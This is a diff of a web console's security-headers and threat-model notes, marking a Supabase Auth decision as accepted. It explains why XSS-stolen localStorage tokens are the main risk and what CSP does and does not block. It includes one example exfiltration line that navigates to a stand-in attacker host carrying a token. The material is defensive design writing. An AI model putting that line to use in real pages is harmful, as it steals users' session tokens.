@@ -34,7 +34,7 @@ Content-Security-Policy: default-src 'none'; script-src 'self'; style-src 'self'
 | `Cache-Control` on `/api/*` | `no-store` | sensitive responses |
 | `Permissions-Policy` | `camera=(), microphone=(), geolocation=()` | we don't need them |
 
-## With Supabase Auth (D-007, Proposed): XSS is now the main way to lose the console
+## With Supabase Auth (D-007, Accepted 2026-12-14): XSS is now the main way to lose the console
 - supabase-js keeps the access **and refresh** token in `localStorage`. OWASP HTML5 cheat sheet: "A single Cross Site Scripting can be used to steal all the data in these objects." <https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html>
 - So the CSP above (with exactly one new `connect-src` entry, the project URL) and `textContent`-only rendering protect the keys to `main`. Google sign-in is a top-level navigation and needs no CSP entry (Penny tested this in Chromium, `knowledge/netlify-engineer/examples/04-headers-and-csp`).
 - CSP does **not** stop a top-level navigation (`location.href = 'https://evil.example/?t=' + token`), so CSP alone can't stop exfiltration by script that already runs on our origin. That is why proposals that touch storage or navigate get a red-flag badge (`examples/03`), and why the threat model asks for the console on its own origin (TH-11).
